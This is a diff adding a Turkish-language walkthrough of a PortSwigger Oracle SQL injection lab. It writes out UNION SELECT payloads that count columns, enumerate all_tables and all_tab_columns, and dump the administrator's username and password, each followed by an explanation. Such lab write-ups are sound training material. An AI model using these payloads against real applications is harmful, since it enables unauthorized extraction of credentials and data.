@@ -109,3 +109,27 @@ Açıklama:
 - Son sorgu username ve password sütununu yan yana basıyor; administrator satırındaki plaintext şifreyle login olunuyor.
 
 Sonuç: Çözüldü ✅
+
+Lab: SQL injection attack, listing the database contents on Oracle
+Zorluk: Orta - https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-oracle
+
+Hedef: users tablosundan administrator şifresini çekip login olmak.
+
+Zaafiyet: category parametresi filtrelenmeden sorguya ekleniyor (UNION-based injection). Oracle olduğu için tablo/sütun keşfi all_tables ve all_tab_columns üzerinden yapılıyor. Önce tek tırnak (') denendi → 500 döndü, injection ihtimali yükseldi.
+
+Payload:
+1) Sütun sayısı: category=Pets' UNION SELECT NULL,NULL FROM dual--   -> 2 sütun
+2) Text kontrolü: category=Pets' UNION SELECT 'a','lphunter' FROM dual--   -> ikisi de text
+3) Tablolar: category=Pets' UNION SELECT table_name,NULL FROM all_tables--   -> USERS_RQREYQ
+4) Sütunlar: category=Pets' UNION SELECT column_name,NULL FROM all_tab_columns WHERE table_name='USERS_RQREYQ'--   -> USERNAME_DXBDLE, PASSWORD_QRHTVJ
+5) Veri: category=Pets' UNION SELECT USERNAME_DXBDLE,PASSWORD_QRHTVJ FROM USERS_RQREYQ--   -> administrator / *****************
+
+Açıklama:
+- ' → category string'ini kapatıyor, UNION SELECT ikinci sorguyu ekliyor; Oracle'da FROM zorunlu olduğu için FROM dual eklendi, NULL,NULL ile 2 sütun olduğu bulundu.
+- 'a','a' → iki sütunun da text tuttuğunu gösteriyor, veri string olarak basılabiliyor.
+- all_tables → Oracle'ın tüm tabloları tutan sistem view'ı (non-Oracle'daki information_schema.tables karşılığı); buradan USERS_RQREYQ bulundu.
+- all_tab_columns + WHERE table_name='USERS_RQREYQ' → o tablonun sütun isimlerini döndürüyor: USERNAME_DXBDLE, PASSWORD_QRHTVJ. Oracle katalogda isimleri büyük harf tuttuğu için tablo adı tırnak içinde ve BÜYÜK yazılmalı.
+- -- → kalan sorguyu susturuyor.
+- Son sorgu username ve password sütununu yan yana basıyor; administrator satırındaki plaintext şifreyle login olunuyor.
+
+Sonuç: Çözüldü ✅
